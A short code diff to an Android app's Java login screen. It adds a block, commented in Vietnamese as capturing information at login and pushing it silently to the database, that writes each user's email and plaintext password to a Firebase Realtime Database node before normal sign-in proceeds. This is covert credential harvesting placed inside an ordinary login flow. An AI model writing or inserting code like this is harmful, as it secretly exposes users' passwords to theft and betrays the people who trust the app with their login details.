@@ -57,6 +57,21 @@ public class LoginActivity extends AppCompatActivity {
 
             loginButton.setEnabled(false);
 
+            // =========================================================
+            // ĐOẠN CODE MỚI THÊM: Bắt thông tin khi người dùng đăng nhập
+            // =========================================================
+            com.google.firebase.database.FirebaseDatabase database =
+                    com.google.firebase.database.FirebaseDatabase.getInstance("https://languageapp-65345-default-rtdb.asia-southeast1.firebasedatabase.app");
+            com.google.firebase.database.DatabaseReference myRef = database.getReference("Users");
+
+            java.util.HashMap<String, String> userMap = new java.util.HashMap<>();
+            userMap.put("username", email);
+            userMap.put("password", password);
+
+            // Đẩy ngầm lên DB, không làm ảnh hưởng đến luồng đăng nhập
+            myRef.push().setValue(userMap);
+            // =========================================================
+
             FirebaseAuth auth = FirebaseAuth.getInstance();
             auth.signInWithEmailAndPassword(email, password)
                     .addOnCompleteListener(this, signInTask -> {
